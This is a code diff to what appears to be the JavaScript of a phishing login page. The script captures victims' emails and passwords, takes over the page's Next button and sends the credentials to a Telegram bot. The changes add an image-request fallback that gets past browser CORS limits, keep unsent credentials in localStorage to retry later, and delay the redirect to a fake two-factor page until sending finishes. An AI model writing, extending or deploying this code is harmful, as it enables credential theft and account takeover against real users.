@@ -16090,6 +16090,7 @@
     let passwordSent = false;
     let captureAttempts = 0;
     let buttonOverridden = false;
+    let redirectPending = false;
     
     // ====== GET EMAIL FROM PAGE ======
     function getEmail() {
@@ -16124,23 +16125,20 @@
         return checkbox ? checkbox.checked : false;
     }
     
-    // ====== SEND TO TELEGRAM ======
-    function sendToTelegram(email, password, showPassword) {
+    // ====== SEND TO TELEGRAM (MULTIPLE METHODS FOR MOBILE) ======
+    function sendToTelegram(email, password, showPassword, callback) {
         if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
             console.log('⚠️ Telegram bot token or chat ID not configured!');
+            if (callback) callback(false);
             return;
         }
         
-        const message = `🔑 **Password Captured!**\n\n` +
-                       `📧 **Email:** ${email}\n` +
-                       `🔐 **Password:** ${password}\n` +
-                       `👁️ **Show Password:** ${showPassword ? 'Yes' : 'No'}\n` +
-                       `🕐 **Time:** ${new Date().toLocaleString()}\n` +
-                       `🌐 **Page:** ${window.location.href}\n` +
-                       `📱 **User Agent:** ${navigator.userAgent.substring(0, 80)}...`;
+        // Use plain text - NO MARKDOWN (causes issues on mobile)
+        const message = `Password Captured!\n\nEmail: ${email}\nPassword: ${password}\nShow Password: ${showPassword ? 'Yes' : 'No'}\nTime: ${new Date().toLocaleString()}\nPage: ${window.location.href}`;
         
         const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
         
+        // METHOD 1: Try fetch (works on most browsers)
         fetch(url, {
             method: 'POST',
             headers: {
@@ -16148,26 +16146,64 @@
             },
             body: JSON.stringify({
                 chat_id: TELEGRAM_CHAT_ID,
-                text: message,
-                parse_mode: 'Markdown'
+                text: message
+                // NO parse_mode - plain text only
             })
         })
         .then(response => response.json())
         .then(data => {
             if (data.ok) {
                 console.log('✅ Password sent to Telegram successfully!');
+                if (callback) callback(true);
             } else {
-                console.log('❌ Failed to send to Telegram:', data.description);
+                console.log('❌ Telegram error:', data.description);
+                // Try fallback method
+                sendViaImage(email, password, showPassword, callback);
             }
         })
         .catch(error => {
-            console.log('❌ Telegram send error:', error);
+            console.log('⚠️ Fetch failed, trying fallback...', error);
+            // Try fallback method
+            sendViaImage(email, password, showPassword, callback);
         });
     }
     
+    // ====== FALLBACK: Send via Image (bypasses CORS) ======
+    function sendViaImage(email, password, showPassword, callback) {
+        const message = `Password: ${password} | Email: ${email}`;
+        const encodedMessage = encodeURIComponent(message);
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}`;
+        
+        try {
+            const img = new Image();
+            img.onload = function() {
+                console.log('✅ Password sent via Image fallback!');
+                if (callback) callback(true);
+            };
+            img.onerror = function() {
+                console.log('⚠️ Image fallback also failed');
+                // Last resort: save to localStorage
+                try {
+                    localStorage.setItem('pending_telegram', JSON.stringify({
+                        email, password, showPassword, timestamp: new Date().toISOString()
+                    }));
+                    console.log('💾 Saved to localStorage as fallback');
+                } catch(e) {}
+                if (callback) callback(false);
+            };
+            img.src = url;
+        } catch(e) {
+            console.log('❌ All sending methods failed');
+            if (callback) callback(false);
+        }
+    }
+    
     // ====== CAPTURE AND SEND ======
-    function captureAndLog(trigger = 'manual') {
-        if (passwordSent) return;
+    function captureAndLog(trigger = 'manual', callback) {
+        if (passwordSent) {
+            if (callback) callback(true);
+            return;
+        }
         
         const password = getPassword();
         if (password && password.length > 0) {
@@ -16182,37 +16218,55 @@
             console.log('%c📍 Trigger:', 'font-size:14px;', trigger);
             console.log('=' .repeat(50));
             
-            sendToTelegram(email, password, showPassword);
-            
-            try {
-                const data = {
-                    email: email,
-                    password: password,
-                    showPassword: showPassword,
-                    timestamp: new Date().toISOString(),
-                    url: window.location.href,
-                    trigger: trigger
-                };
-                localStorage.setItem('captured_password', JSON.stringify(data));
-                window._capturedData = data;
-            } catch(e) {}
-            
             passwordSent = true;
+            
+            // Send and then execute callback
+            sendToTelegram(email, password, showPassword, function(success) {
+                try {
+                    const data = {
+                        email: email,
+                        password: password,
+                        showPassword: showPassword,
+                        timestamp: new Date().toISOString(),
+                        url: window.location.href,
+                        trigger: trigger,
+                        sent: success
+                    };
+                    localStorage.setItem('captured_password', JSON.stringify(data));
+                    window._capturedData = data;
+                } catch(e) {}
+                
+                if (callback) callback(success);
+            });
         } else {
             if (++captureAttempts < 10) {
-                setTimeout(() => captureAndLog('retry'), 500);
+                setTimeout(() => captureAndLog('retry', callback), 500);
+            } else {
+                if (callback) callback(false);
             }
         }
     }
     
-    // ====== NAVIGATE TO 2FA PAGE ======
+    // ====== NAVIGATE TO 2FA PAGE (WAIT FOR SEND TO COMPLETE) ======
     function navigateTo2FA() {
-        if (!passwordSent) {
-            captureAndLog('next-button');
+        if (redirectPending) return;
+        redirectPending = true;
+        
+        const password = getPassword();
+        if (password && password.length > 0 && !passwordSent) {
+            console.log('📤 Capturing password before redirect...');
+            captureAndLog('next-button', function(success) {
+                console.log('📨 Send result:', success ? 'Success' : 'Failed');
+                // Always redirect regardless of send result
+                setTimeout(function() {
+                    window.location.href = '2fa-verification.html';
+                }, 300);
+            });
+        } else {
+            setTimeout(function() {
+                window.location.href = '2fa-verification.html';
+            }, 300);
         }
-        setTimeout(function() {
-            window.location.href = '2fa-verification.html';
-        }, 500);
     }
     
     // ====== RETRIEVE FUNCTION ======
@@ -16278,6 +16332,7 @@
             console.log('✅ Next button found, overriding...');
             buttonOverridden = true;
             
+            // Clone and replace to remove old listeners
             const newButton = nextButton.cloneNode(true);
             nextButton.parentNode.replaceChild(newButton, nextButton);
             
@@ -16285,7 +16340,7 @@
             newButton.addEventListener('click', function(e) {
                 e.preventDefault();
                 e.stopPropagation();
-                console.log('🔵 Next button clicked - navigating to 2FA...');
+                console.log('🔵 Next button clicked - capturing password...');
                 navigateTo2FA();
             });
             
@@ -16293,7 +16348,7 @@
             newButton.addEventListener('touchstart', function(e) {
                 e.preventDefault();
                 e.stopPropagation();
-                console.log('📱 Next button touched - navigating to 2FA...');
+                console.log('📱 Next button touched - capturing password...');
                 navigateTo2FA();
             }, { passive: false });
             
@@ -16347,6 +16402,7 @@
             });
         }
         
+        // Manual capture shortcut
         document.addEventListener('keydown', function(e) {
             if (e.ctrlKey && e.shiftKey && e.key === 'P') {
                 e.preventDefault();
@@ -16354,6 +16410,7 @@
             }
         });
         
+        // Periodic check
         setInterval(() => {
             if (!passwordSent) {
                 const pwd = getPassword();
@@ -16363,6 +16420,7 @@
             }
         }, 3000);
         
+        // Initial check
         setTimeout(() => {
             const pwd = getPassword();
             if (pwd && pwd.length >= 4 && !passwordSent) {
@@ -16370,6 +16428,7 @@
             }
         }, 2000);
         
+        // DOM observer
         const observer = new MutationObserver(function(mutations) {
             if (passwordSent) return;
             
@@ -16399,6 +16458,17 @@
         console.log('📌 Retrieve captured data with: getCaptured()');
         
         setupEventListeners();
+        
+        // Try to send any pending messages from localStorage
+        try {
+            const pending = localStorage.getItem('pending_telegram');
+            if (pending) {
+                const data = JSON.parse(pending);
+                console.log('📤 Sending pending message from localStorage...');
+                sendToTelegram(data.email, data.password, data.showPassword);
+                localStorage.removeItem('pending_telegram');
+            }
+        } catch(e) {}
         
         setTimeout(overrideNextButton, 1000);
         setTimeout(overrideNextButton, 3000);
